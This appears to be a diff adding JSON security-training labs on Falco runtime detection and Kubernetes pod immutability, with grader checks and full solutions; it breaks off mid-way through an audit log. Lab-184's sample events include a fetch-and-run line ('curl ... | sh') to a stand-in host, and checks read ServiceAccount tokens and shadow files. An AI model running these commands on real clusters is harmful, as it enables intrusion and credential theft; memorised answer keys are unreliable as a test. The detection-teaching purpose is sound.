@@ -1,0 +1,2620 @@
+[
+  {
+    "id": "lab-181",
+    "number": 181,
+    "title": "Enrich and Escalate a Default Falco Rule",
+    "domain": 6,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "rules",
+      "tuning"
+    ],
+    "summary": "Override a default rule's output and priority from the local rules file, without touching the upstream rules.",
+    "scenario": "The SOC wants *Terminal shell in container* alerts to include the image **tag**, and to be raised from Notice to **Warning** so they reach the pager.\n\nIn `/etc/falco/falco_rules.local.yaml`, override the default rule so that:\n\n- its output is `A shell was spawned in a container with an attached terminal (user=%user.name user_loginuid=%user.loginuid command=%proc.cmdline container_id=%container.id image=%container.image.repository:%container.image.tag k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)`\n- its priority is `WARNING`.\n\nUse `override` (replace), not a copy of the rule. Do not edit `/etc/falco/falco_rules.yaml`. Make the running Falco use the change.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n"
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "08:12:40.118204771",
+          "evt.datetime": "2026-01-15T08:12:40.118204771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "bash",
+          "proc.exepath": "/bin/bash",
+          "proc.cmdline": "bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The override lives in the local file",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco_rules.local.yaml",
+            "query": "[0].override.output",
+            "equals": "replace"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco_rules.local.yaml",
+            "query": "[0].override.priority",
+            "equals": "replace"
+          },
+          {
+            "type": "fileContains",
+            "path": "/etc/falco/falco_rules.yaml",
+            "pattern": "image_tag|user_loginuid",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Shell alerts are enriched Warnings",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -E \"Warning A shell was spawned in a container with an attached terminal \\\\(user=root user_loginuid=-1 command=bash container_id=\\\\S+ image=nginx:1\\\\.27 k8s_ns=shop k8s_pod=web\\\\)\"",
+            "contains": "image=nginx:1.27"
+          },
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -cE \"Notice A shell was spawned\"",
+            "matches": "^0$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "A rule entry with the same name plus `override: {output: replace, priority: replace}` replaces just those keys.",
+        "cost": 10
+      },
+      {
+        "text": "Falco loads `falco_rules.local.yaml` after the default file, so the override applies. Restart Falco to load it.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/falco_rules.local.yaml\n# Your custom rules!\n- rule: Terminal shell in container\n  output: >\n    A shell was spawned in a container with an attached terminal (user=%user.name user_loginuid=%user.loginuid\n    command=%proc.cmdline container_id=%container.id image=%container.image.repository:%container.image.tag\n    k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: WARNING\n  override:\n    output: replace\n    priority: replace\nEOF",
+      "falco --validate /etc/falco/falco_rules.local.yaml",
+      "systemctl restart falco",
+      "journalctl -u falco --no-pager | grep 'shell was spawned'"
+    ],
+    "explanation": "Upstream rules are updated with every Falco release, so edits to `falco_rules.yaml` are lost on upgrade. `override` lets a later file replace (or `append` to) individual keys of an existing rule, list or macro. Valid replace keys include `condition`, `output`, `priority`, `desc`, `tags` and `exceptions`.\n\nPriorities route alerts: outputs and falcosidekick filter by them. Raising a rule's priority is how you say \"this one pages\"; adding fields like the image tag saves the responder a lookup.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/overriding/",
+      "https://falco.org/docs/concepts/rules/supported-fields/"
+    ]
+  },
+  {
+    "id": "lab-182",
+    "number": 182,
+    "title": "Extend Falco's Sensitive Files",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "rules",
+      "serviceaccounts"
+    ],
+    "summary": "Append to a default list and macro so an existing rule covers more files.",
+    "scenario": "*Read sensitive file untrusted* watches a list of files such as `/etc/shadow`. The team wants it to also cover:\n\n- `/etc/gshadow`, by **appending** to the list `sensitive_file_names`;\n- anything under `/var/run/secrets/kubernetes.io/serviceaccount/` (the mounted API token), by **appending** to the macro `sensitive_files`.\n\nPut both changes in `/etc/falco/rules.d/sensitive-files.yaml`, without redefining the rule or editing `/etc/falco/falco_rules.yaml`. Make the running Falco use them.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The list and macro are appended in a separate file",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/rules.d/sensitive-files.yaml",
+            "query": "[0].override.items",
+            "equals": "append"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/rules.d/sensitive-files.yaml",
+            "query": "[1].override.condition",
+            "equals": "append"
+          },
+          {
+            "type": "fileContains",
+            "path": "/etc/falco/rules.d/sensitive-files.yaml",
+            "pattern": "-\\s*rule:",
+            "negate": true
+          },
+          {
+            "type": "fileContains",
+            "path": "/etc/falco/falco_rules.yaml",
+            "pattern": "gshadow",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Token and gshadow reads alert, /etc/shadow still does",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- cat /var/run/secrets/kubernetes.io/serviceaccount/token >/dev/null 2>&1; journalctl -u falco --no-pager | grep -c 'Sensitive file opened.*file=/var/run/secrets/kubernetes.io/serviceaccount/token'",
+            "matches": "^[1-9][0-9]*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- cat /etc/gshadow >/dev/null 2>&1; kubectl exec web -n shop -- cat /etc/shadow >/dev/null 2>&1; journalctl -u falco --no-pager | grep -cE 'Sensitive file opened.*file=/etc/g?shadow'",
+            "matches": "^2$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Ordinary files do not",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- cat /etc/hostname >/dev/null 2>&1; journalctl -u falco --no-pager | grep -c 'file=/etc/hostname'",
+            "matches": "^0$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Lists use `override: {items: append}`; macros use `override: {condition: append}`.",
+        "cost": 10
+      },
+      {
+        "text": "An appended condition is added as-is after the existing one, so start it with `or`.",
+        "cost": 5
+      },
+      {
+        "text": "`systemctl restart falco`, then test with `kubectl exec web -n shop -- cat /var/run/secrets/kubernetes.io/serviceaccount/token`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/rules.d/sensitive-files.yaml\n- list: sensitive_file_names\n  items: [/etc/gshadow]\n  override:\n    items: append\n\n- macro: sensitive_files\n  condition: or fd.name startswith /var/run/secrets/kubernetes.io/serviceaccount/\n  override:\n    condition: append\nEOF",
+      "falco --validate /etc/falco/rules.d/sensitive-files.yaml",
+      "systemctl restart falco",
+      "kubectl exec web -n shop -- cat /var/run/secrets/kubernetes.io/serviceaccount/token",
+      "journalctl -u falco --no-pager | grep 'Sensitive file'"
+    ],
+    "explanation": "Lists and macros are the extension points of Falco's rule set: every rule that uses `sensitive_files` now covers the ServiceAccount token, without copying any rule. That keeps your changes small and lets upstream improvements to the rule itself keep flowing in.\n\nReading the mounted token is how an attacker in a pod pivots to the API server. Legitimate readers exist (client libraries read it at start), so pair this with exceptions for the processes that should, or better, set `automountServiceAccountToken: false` where the API is not needed.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/overriding/",
+      "https://kubernetes.io/docs/concepts/security/service-accounts/"
+    ]
+  },
+  {
+    "id": "lab-183",
+    "number": 183,
+    "title": "Detect Container Drift",
+    "domain": 6,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "immutability",
+      "rules"
+    ],
+    "summary": "Alert when binaries are added to a running container or executed from writable paths.",
+    "scenario": "Attackers who get into a container usually bring tools: they drop binaries into `/usr/local/bin` or run them from `/tmp`. Create `/etc/falco/rules.d/drift.yaml` with:\n\n1. A list `bin_dirs` with `/bin`, `/sbin`, `/usr/bin`, `/usr/sbin`, `/usr/local/bin`.\n2. Rule `Write below binary dir in container` (priority `ERROR`): a file opened for writing **directly in** one of those directories, inside a container. Output starts with `Binary directory written in container` and includes `file=%fd.name` and `k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name`.\n3. Rule `Execution from writable path in container` (priority `CRITICAL`): a process started in a container whose executable path starts with `/tmp/` or `/dev/shm/`. Output starts with `Process launched from a writable path` and includes `exe=%proc.exepath` and `k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name`.\n\nLoad them into the running Falco.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The rules are valid and loaded",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "falco --validate /etc/falco/rules.d/drift.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "systemctl is-active falco",
+            "matches": "^active$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Writes to binary directories alert",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- cp /bin/busybox /usr/local/bin/nc >/dev/null 2>&1; kubectl exec web -n shop -- /tmp/.x/payload >/dev/null 2>&1; kubectl exec web -n shop -- touch /tmp/ok >/dev/null 2>&1; kubectl exec web -n shop -- /usr/sbin/nginx -t >/dev/null 2>&1; journalctl -u falco --no-pager | grep -E 'Error Binary directory written in container'",
+            "contains": "file=/usr/local/bin/nc"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- cp /bin/busybox /usr/local/bin/nc >/dev/null 2>&1; kubectl exec web -n shop -- /tmp/.x/payload >/dev/null 2>&1; kubectl exec web -n shop -- touch /tmp/ok >/dev/null 2>&1; kubectl exec web -n shop -- /usr/sbin/nginx -t >/dev/null 2>&1; journalctl -u falco --no-pager | grep 'Binary directory written' | grep -c 'file=/tmp/ok'",
+            "matches": "^0$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Execution from /tmp alerts",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- cp /bin/busybox /usr/local/bin/nc >/dev/null 2>&1; kubectl exec web -n shop -- /tmp/.x/payload >/dev/null 2>&1; kubectl exec web -n shop -- touch /tmp/ok >/dev/null 2>&1; kubectl exec web -n shop -- /usr/sbin/nginx -t >/dev/null 2>&1; journalctl -u falco --no-pager | grep -E 'Critical Process launched from a writable path'",
+            "contains": "exe=/tmp/.x/payload"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- cp /bin/busybox /usr/local/bin/nc >/dev/null 2>&1; kubectl exec web -n shop -- /tmp/.x/payload >/dev/null 2>&1; kubectl exec web -n shop -- touch /tmp/ok >/dev/null 2>&1; kubectl exec web -n shop -- /usr/sbin/nginx -t >/dev/null 2>&1; journalctl -u falco --no-pager | grep 'Process launched from a writable path' | grep -c 'exe=/usr/sbin/nginx'",
+            "matches": "^0$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`fd.directory` is the directory part of `fd.name`: `fd.directory in (bin_dirs)` matches `/usr/local/bin/nc` but not `/usr/local/bin/sub/x`.",
+        "cost": 10
+      },
+      {
+        "text": "For executions use `spawned_process` and `proc.exepath startswith /tmp/`.",
+        "cost": 5
+      },
+      {
+        "text": "Test: `kubectl exec web -n shop -- cp /bin/busybox /usr/local/bin/nc` and `kubectl exec web -n shop -- /tmp/x`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/rules.d/drift.yaml\n- list: bin_dirs\n  items: [/bin, /sbin, /usr/bin, /usr/sbin, /usr/local/bin]\n\n- rule: Write below binary dir in container\n  desc: A file was written to a system binary directory inside a container (container drift).\n  condition: open_write and container and fd.directory in (bin_dirs)\n  output: Binary directory written in container (file=%fd.name process=%proc.name command=%proc.cmdline k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: ERROR\n  tags: [container, drift, mitre_persistence]\n\n- rule: Execution from writable path in container\n  desc: A process was started from /tmp or /dev/shm inside a container.\n  condition: spawned_process and container and (proc.exepath startswith /tmp/ or proc.exepath startswith /dev/shm/)\n  output: Process launched from a writable path (exe=%proc.exepath command=%proc.cmdline k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: CRITICAL\n  tags: [container, drift, mitre_execution]\nEOF",
+      "falco --validate /etc/falco/rules.d/drift.yaml",
+      "systemctl restart falco",
+      "kubectl exec web -n shop -- cp /bin/busybox /usr/local/bin/nc",
+      "journalctl -u falco --no-pager | grep -E 'Binary directory|writable path'"
+    ],
+    "explanation": "*Drift* is any change to a running container compared to its image. An image is built, scanned and signed once; anything added afterwards bypassed all of that. Writes to binary directories and executions from writable, often memory-backed paths are the two most reliable drift signals.\n\nPrevention and detection go together: `readOnlyRootFilesystem: true` stops the writes, `noexec` mounts and seccomp narrow what can be executed, and these rules tell you when someone tried anyway.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/supported-fields/#field-class-fd",
+      "https://falco.org/blog/falco-0-34-0/"
+    ]
+  },
+  {
+    "id": "lab-184",
+    "number": 184,
+    "title": "Catch Remote Code Execution in a Web Server",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "rules",
+      "incident-response"
+    ],
+    "summary": "Use the parent process to tell an exploited web server from routine shell use.",
+    "scenario": "Web servers never need to start a shell. If `nginx` (or `httpd`, `apache2`, `lighttpd`) is the **parent** of a shell, the application has almost certainly been exploited.\n\n1. Create `/etc/falco/rules.d/web-shell.yaml` with a list `web_server_binaries` and a rule `Shell spawned by web server` (priority `CRITICAL`) that fires when a shell (`shell_procs`) is started in a container **by** one of those binaries. Output starts with `Shell spawned by web server` and includes `parent=%proc.pname command=%proc.cmdline` and `k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name`.\n2. Load it into the running Falco. Falco has already recorded today's events: find the exploited pod and write it as `namespace/pod` to `/root/rce.txt`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: storefront\n  namespace: shop\n  labels:\n    app: storefront\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: catalog\n  namespace: shop\n  labels:\n    app: catalog\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n"
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "2ad6f3d6e859",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "storefront",
+          "evt.time": "07:00:00.218004771",
+          "evt.datetime": "2026-01-15T07:00:00.218004771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c nginx -s reload",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "2ad6f3d6e859",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "storefront",
+          "evt.time": "09:31:12.004211874",
+          "evt.datetime": "2026-01-15T09:31:12.004211874Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c id;uname -a",
+          "proc.pname": "nginx",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "2ad6f3d6e859",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "storefront",
+          "evt.time": "09:31:20.551203918",
+          "evt.datetime": "2026-01-15T09:31:20.551203918Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c curl -s http://203.0.113.9/k | sh",
+          "proc.pname": "nginx",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "a038bb1624b1",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "catalog",
+          "evt.time": "08:00:01.330194021",
+          "evt.datetime": "2026-01-15T08:00:01.330194021Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c python3 /app/migrate.py",
+          "proc.pname": "python3",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The rule is loaded",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "falco --validate /etc/falco/rules.d/web-shell.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/rules.d/web-shell.yaml",
+            "query": "[1].priority",
+            "equals": "CRITICAL"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Only shells started by the web server alert",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -E \"Critical Shell spawned by web server \\\\(parent=nginx command=sh -c curl\"",
+            "contains": "k8s_pod=storefront"
+          },
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -cE \"Shell spawned by web server\"",
+            "matches": "^2$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec storefront -n shop -- sh -c date >/dev/null 2>&1; journalctl -u falco --no-pager | grep -c 'Shell spawned by web server'",
+            "matches": "^2$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The exploited pod is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/rce.txt",
+            "matches": "^\\s*shop/storefront\\s*$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`proc.pname` is the parent process name. `spawned_process and container and shell_procs and proc.pname in (web_server_binaries)`.",
+        "cost": 10
+      },
+      {
+        "text": "Shells started by `kubectl exec` have the container runtime (`runc`) as parent, so they do not match.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/rules.d/web-shell.yaml\n- list: web_server_binaries\n  items: [nginx, httpd, apache2, lighttpd]\n\n- rule: Shell spawned by web server\n  desc: A web server process started a shell, typical of remote code execution through the web application.\n  condition: spawned_process and container and shell_procs and proc.pname in (web_server_binaries)\n  output: Shell spawned by web server (parent=%proc.pname command=%proc.cmdline container_id=%container.id image=%container.image.repository k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: CRITICAL\n  tags: [container, shell, mitre_execution, T1190]\nEOF",
+      "falco --validate /etc/falco/rules.d/web-shell.yaml",
+      "systemctl restart falco",
+      "journalctl -u falco --no-pager | grep 'Shell spawned by web server'",
+      "echo shop/storefront > /root/rce.txt"
+    ],
+    "explanation": "Process ancestry is one of the strongest runtime signals. The same `sh -c` is routine when an operator runs it through `kubectl exec` (parent `runc`) and alarming when nginx runs it (a web shell, an injected command, a deserialization exploit).\n\nFalco exposes the parent (`proc.pname`) and further ancestors (`proc.aname[2]`, ...). Rules keyed on ancestry are low-noise because legitimate software rarely breaks the pattern, which makes them good candidates for high priorities and automated response.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/supported-fields/#field-class-proc",
+      "https://attack.mitre.org/techniques/T1190/"
+    ]
+  },
+  {
+    "id": "lab-185",
+    "number": 185,
+    "title": "Remove Mutable Pods",
+    "domain": 6,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "immutability",
+      "runtime-security",
+      "securitycontext"
+    ],
+    "summary": "Find the pods that can change at runtime and remove them, keeping only immutable ones.",
+    "scenario": "In namespace `prod`, a pod counts as **immutable** only if every container has `readOnlyRootFilesystem: true` **and** is not `privileged` (a privileged container can remount anything).\n\n1. Write the names of the pods in `prod` that are **not** immutable to `/root/mutable.txt`, one per line, sorted.\n2. Delete those pods. Leave the immutable ones running.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: prod\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: api\n  namespace: prod\n  labels:\n    app: api\nspec:\n  containers:\n  - name: app\n    image: nginxinc/nginx-unprivileged:1.27-alpine\n    securityContext:\n      readOnlyRootFilesystem: true\n      runAsNonRoot: true\n      runAsUser: 101\n    volumeMounts:\n    - name: tmp\n      mountPath: /tmp\n  volumes:\n  - name: tmp\n    emptyDir: {}\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: cache\n  namespace: prod\n  labels:\n    app: cache\nspec:\n  containers:\n  - name: app\n    image: redis:7.4-alpine\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: worker\n  namespace: prod\n  labels:\n    app: worker\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      readOnlyRootFilesystem: true\n      privileged: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: metrics\n  namespace: prod\n  labels:\n    app: metrics\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      readOnlyRootFilesystem: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: legacy\n  namespace: prod\n  labels:\n    app: legacy\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      readOnlyRootFilesystem: false\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The mutable pods are listed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/mutable.txt",
+            "matches": "^cache\\nlegacy\\nworker\\n?$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Only immutable pods remain",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "cache",
+            "namespace": "prod",
+            "negate": true
+          },
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "legacy",
+            "namespace": "prod",
+            "negate": true
+          },
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "worker",
+            "namespace": "prod",
+            "negate": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "api",
+            "query": "status.phase",
+            "namespace": "prod",
+            "equals": "Running"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "metrics",
+            "query": "status.phase",
+            "namespace": "prod",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl get pods -n prod -o custom-columns=NAME:.metadata.name,RO:.spec.containers[*].securityContext.readOnlyRootFilesystem,PRIV:.spec.containers[*].securityContext.privileged`",
+        "cost": 10
+      },
+      {
+        "text": "`<none>` means the field is unset, which for `readOnlyRootFilesystem` means writable.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "kubectl get pods -n prod -o custom-columns=NAME:.metadata.name,RO:.spec.containers[*].securityContext.readOnlyRootFilesystem,PRIV:.spec.containers[*].securityContext.privileged",
+      "printf 'cache\\nlegacy\\nworker\\n' > /root/mutable.txt",
+      "kubectl delete pod cache legacy worker -n prod"
+    ],
+    "explanation": "The exam phrasing \"delete pods that are not immutable\" usually means: root filesystem writable, or privileged. A privileged container has every capability and can remount the root filesystem read-write, so `readOnlyRootFilesystem` alone means nothing there.\n\nIn a real cluster, fix the owners (Deployments, StatefulSets) rather than only deleting pods, and enforce the property at admission so mutable pods cannot come back.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/",
+      "https://kubernetes.io/docs/concepts/security/pod-security-standards/"
+    ]
+  },
+  {
+    "id": "lab-186",
+    "number": 186,
+    "title": "Find Who Created a Privileged Pod",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "audit-analysis",
+      "forensics",
+      "pod-security-admission"
+    ],
+    "summary": "Use request bodies in the audit log to find a privileged pod's author, then stop it happening again.",
+    "scenario": "A privileged pod with `hostPID` was found in namespace `team-b`. The audit policy records pod creation at `Request` level, so the log at `/var/log/kubernetes/audit/audit.log` contains the request bodies.\n\n1. Find the user who successfully created the privileged pod. Write the username to `/root/incident/user.txt` and the pod name to `/root/incident/pod.txt`.\n2. Delete the pod.\n3. Enforce the Pod Security Standard **baseline** on `team-b` so privileged pods are rejected there.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: team-a\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: team-b\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: api\n  namespace: team-b\n  labels:\n    app: api\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: debug-tools\n  namespace: team-b\n  labels:\n    app: debug-tools\nspec:\n  hostPID: true\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      privileged: true\n"
+      ],
+      "files": [
+        {
+          "path": "/var/log/kubernetes/audit/audit.log",
+          "content": "{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Request\",\"auditID\":\"9e7a0001-3c1b-4d2e-8f90-1a2b3c4d0001\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/team-a/pods\",\"verb\":\"create\",\"user\":{\"username\":\"ana\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.21\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"team-a\",\"apiVersion\":\"v1\",\"name\":\"web\"},\"responseStatus\":{\"metadata\":{},\"code\":201},\"requestReceivedTimestamp\":\"2026-01-14T08:01:10.120000Z\",\"stageTimestamp\":\"2026-01-14T08:01:10.141000Z\",\"requestObject\":{\"kind\":\"Pod\",\"apiVersion\":\"v1\",\"metadata\":{\"name\":\"web\",\"namespace\":\"team-a\"},\"spec\":{\"containers\":[{\"name\":\"app\",\"image\":\"nginx:1.27\"}]}}}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Request\",\"auditID\":\"9e7a0002-3c1b-4d2e-8f90-1a2b3c4d0002\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/team-b/pods\",\"verb\":\"create\",\"user\":{\"username\":\"tom\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.35\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) 